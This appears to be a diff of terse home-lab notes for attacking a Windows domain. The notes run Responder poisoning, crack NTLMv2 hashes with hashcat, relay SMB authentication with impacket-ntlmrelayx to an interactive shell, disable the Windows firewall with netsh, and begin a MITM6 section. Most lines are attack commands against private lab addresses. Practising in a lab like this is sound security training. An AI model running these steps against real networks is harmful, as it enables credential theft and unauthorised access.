@@ -15,6 +15,7 @@ Join domain
 sudo apt update
 
 #**kali**
+
 sudo apt install responder hashcat -y
 
 
@@ -29,7 +30,7 @@ win+R
 
 \\network\file
 
-**Kali**
+-##**Kali**
 
 mkdir lopa
 
@@ -70,45 +71,59 @@ hashcat -m 5600 hash.txt password.txt
 
 
 
-**SMB**
+--##**SMB**
 
 
 
-**Kali Linux **
-Bash
+---**Kali Linux **
+
+--Bash
+
 echo "192.168.10.2" > target.txt
 cat target.txt
+
 sudo nano /etc/responder/Responder.conf
+
 
 SMB = Off HTTP = Off HTTPS = Off
 
 
-Bash
+
+--Bash
+
 sudo impacket-ntlmrelayx -tf target.txt -smb2support -i
 
-Bash
+--Bash
+
 sudo responder -I eth0 -dw
 
-**server **
+##**server **
+
 \\network\file
 
-**Kali**
+##**Kali**
+
 nc 127.0.0.1 11000
 
-Plaintext
+---Plaintext
+
 help
+
 shares
 
-**if problem nc **
-**win10**
+---**if problem nc **
+
+##**win10**
+
 netsh advfirewall set allprofiles state off
 
 net start lanmanserver
 
-kaLI
+##kaLI
+
 nmap -p 445 192.168.10.2
 
-**MITM6**
+---##**MITM6**
 
 Sudo apt update
 
